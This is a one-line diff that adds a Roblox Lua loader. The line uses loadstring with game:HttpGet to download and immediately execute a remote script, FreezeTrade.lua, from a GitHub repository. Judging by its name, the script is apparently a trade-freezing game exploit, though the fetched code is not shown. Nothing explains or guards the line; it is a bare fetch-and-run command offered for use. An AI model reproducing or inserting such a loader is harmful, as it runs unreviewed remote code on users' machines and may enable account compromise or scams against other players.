@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Op-Brainrot/Freeze.Trade/refs/heads/main/FreezeTrade.lua"))()
